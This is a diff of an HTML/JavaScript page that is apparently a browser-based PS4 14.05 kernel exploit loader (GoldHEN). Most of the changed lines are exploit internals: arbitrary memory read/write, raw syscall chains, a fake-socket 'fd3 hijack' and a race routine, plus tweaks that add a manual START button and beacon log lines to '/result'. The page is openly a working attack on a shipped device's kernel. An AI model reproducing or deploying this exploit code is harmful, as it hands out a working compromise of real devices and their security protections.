+                  // xiBryan fix: connect to a closed loopback port (127.0.0.1:1) so connect()
+                  // fails immediately. The old target 192.168.0.111:1992 dropped SYNs on other
+                  // networks, making this blocking connect() hang the page for minutes after PARKS.
+                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x00); RW.write8(SADDR+3n,0x01);
+                  RW.write8(SADDR+4n,127); RW.write8(SADDR+5n,0); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,1);
                   doSys(97,2n,1n,0n,0n,0n,pg398++);
                   logFd=RW.read64(SCR);
                   doSys(98,logFd,SADDR,16n,0n,0n,pg398++);
@@ -1036,6 +1160,8 @@ function run(){
                   await wr64only(P+0x28n, 0x100000n);
                   await wr64only(P+0x800n, 0x0000567800000000n);
                   await wr64only(P+0x808n, 0n);
+                  var SIGM=PAD+0xf80n, OLDM=PAD+0xf90n;
+                  for(var siS=0; siS<16; siS++){ RW.write8(SIGM+BigInt(siS),0xff); RW.write8(OLDM+BigInt(siS),0); }
                   plog("X1408S-SETUP","fake-file/fake-socket P patched for fd3 hijack");
                   var doRace=async function(idR,extraCalls,postCalls,waitMs,delayCalls,preCalls){
                     RW.write64(A0,BigInt(idR)<<32n); RW.write64(A0+8n,0n); RW.write64(A0+0x10n,0n);
@@ -1047,7 +1173,7 @@ function run(){
                       RW.write64(pr.a0,BigInt(pid)<<32n); RW.write64(pr.a0+8n,0n); RW.write64(pr.a0+0x10n,0n);
                       zR(pr.da,0x30); RW.write32(pr.da,1); RW.write32(pr.da+4n,pid);
                       RW.write32(pr.flg,0); RW.write32(pr.flg+4n,0);
-                      wBuildCalls(pr.rig,[{num:54,args:[fd398,cmdDce,pr.a0],save:pr.rig.F},{num:54,args:[3n,0x20000000n,0n]}],0n,0n,pr.rig.F+0x30n,0);
+                      wBuildCalls(pr.rig,[{num:340,args:[3n,SIGM,0n]},{num:54,args:[fd398,cmdDce,pr.a0],save:pr.rig.F},{num:54,args:[3n,0x20000000n,0n]}],0n,0n,pr.rig.F+0x30n,0);
                     }
                     sub1Setup();
                     wBuildCalls(rig1,[{num:54,args:[fd398,0xc0308203n,A1],save:rig1.F},{num:999,args:[],save:rig1.F+0x38n}],FLG2,0n,rig1.F+0x30n,0);
@@ -1785,8 +1911,7 @@ function run(){
 var __started=false;
 function __go(){ if(__started) return; __started=true; try{ var b=document.getElementById("b"); b.className="off"; b.disabled=true; }catch(e){} setTimeout(run,0); }
 document.getElementById("b").onclick=__go;
-// Auto-start after the output panel is ready.
-window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:true});
+// Manual start: waits for the START button click.
 
 </script>
 <script>
@@ -1798,7 +1923,6 @@ window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:tru
   var btn = document.getElementById("b");
   var goldBtn = document.getElementById("btn-hen");
   var lines = [];
-  var lineClasses = [];
   var LOGMAX = 400;
   var origPlog = window.plog;
 
@@ -1813,28 +1937,10 @@ window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:tru
     if (/DONE|OK|PROVEN|READY|PASS|HIT|WIN|FOUND/i.test(text)) return "ok";
     return "";
   }
-  function renderLines() {
-    if (!logEl) return;
-    var fragment = document.createDocumentFragment();
-    var start = Math.max(0, lines.length - LOGMAX);
-    for (var i = start; i < lines.length; i++) {
-      var row = document.createElement("div");
-      row.textContent = lines[i];
-      var cls = lineClasses[i] || classFor(lines[i]);
-      if (cls) row.className = cls;
-      fragment.appendChild(row);
-    }
-    logEl.textContent = "";
-    logEl.appendChild(fragment);
-    logEl.scrollTop = logEl.scrollHeight;
-  }
-  // Renderização sob demanda: evita trabalho de DOM enquanto o painel está fechado.
-  window.__reisRenderLogs = renderLines;
   function addLine(text, forceCls) {
     lines.push(text);
-    lineClasses.push(forceCls || classFor(text));
-    if (lines.length > LOGMAX) { lines.shift(); lineClasses.shift(); }
-    if (!logEl || !document.body.classList.contains("show-log")) return;
+    if (lines.length > LOGMAX) lines.shift();
+    if (!logEl) return;
     var row = document.createElement("div");
     row.textContent = text;
     var cls = forceCls || classFor(text);
@@ -1880,6 +1986,7 @@ window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:tru
     } catch (e) {}
     var text = String(tag || "") + (detail === undefined || detail === null || detail === "" ? "" : "  " + String(detail));
     addLine(text);
+    try { if (navigator.sendBeacon) navigator.sendBeacon("/result", text + "\n"); } catch (e) {}
     try { statusFor(String(tag || ""), detail); } catch (e) {}
     if (!sentDone && String(tag || "") === "X1408S-DONE") {
       sentDone = true;
@@ -1895,9 +2002,9 @@ window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:tru
 
   var m = /PlayStation/.test(navigator.userAgent || "");
   setSt("READY", "");
-  addLine("REIS PS4  //  PS4 14.05  //  GoldHEN", "dim");
+  addLine("MANSOOR0X  //  PS4 14.05  //  GoldHEN", "dim");
   addLine("KEX  app " + (m ? "PS4 browser" : navigator.userAgent || "browser") + "  //  attempt " + window.__kexAttempt, "dim");
-  addLine("REIS PS4  automatic start enabled", "dim");
+  addLine("MANSOOR0X  press START to run", "dim");
 
   if (btn) {
     btn.addEventListener("click", function () {
@@ -1912,21 +2019,10 @@ window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:tru
   window.addEventListener("pagehide", function () {
     sendTail("PAGEHIDE");
   });
+  try {
+    if (/[?&]auto=1/.test(location.search || "")) setTimeout(function () { try { if (btn) btn.click(); } catch (e) {} }, 80);
+  } catch (e) {}
 })();
 </script>
-<script>
-(function(){
- var toggle=document.getElementById('toggle-log'),badge=document.getElementById('visual-state'),message=document.getElementById('visual-message'),percent=document.getElementById('visual-percent'),visualFill=document.getElementById('visual-fill'),orig=window.plog;
- toggle.addEventListener('click',function(){var open=document.body.classList.toggle('show-log');toggle.textContent=open?'Ocultar detalhes técnicos':'Visualizar detalhes técnicos';toggle.setAttribute('aria-expanded',String(open));if(open&&typeof window.__reisRenderLogs==='function')window.__reisRenderLogs();});
- function update(tag,detail){
-  var text=String(tag||'')+' '+String(detail||'');var originalFill=document.getElementById('fill');var raw=parseFloat(originalFill&&originalFill.style.width||'0');var val=Number.isFinite(raw)?Math.min(100,Math.max(0,raw)):0;
-  if(/RETRY|NOWIN/i.test(text))val=0;
-  visualFill.style.width=val+'%';percent.textContent=Math.round(val)+'%';
-  if(/ERR|FAIL|ABORT|MISS|NOMATCH|THREW|MISMATCH/i.test(text)){badge.textContent='Atenção: falha detectada';badge.style.color='#ff9eac';message.textContent='Veja os detalhes técnicos para entender o erro.';/* Os detalhes permanecem ocultos ate o clique do usuario. */}
-  else if(tag==='X1408S-DONE'){badge.textContent='Etapa concluída';badge.style.color='#83efbd';message.textContent='O programa informou conclusão.';visualFill.style.width='100%';percent.textContent='100%';}
-  else{badge.textContent='Em execução';message.textContent='Etapa: '+String(tag||'processando').slice(0,45);}
- }
- window.plog=function(tag,detail){if(orig)orig.apply(this,arguments);update(tag,detail)};
-})();
-</script></body>
+</body>
 </html>
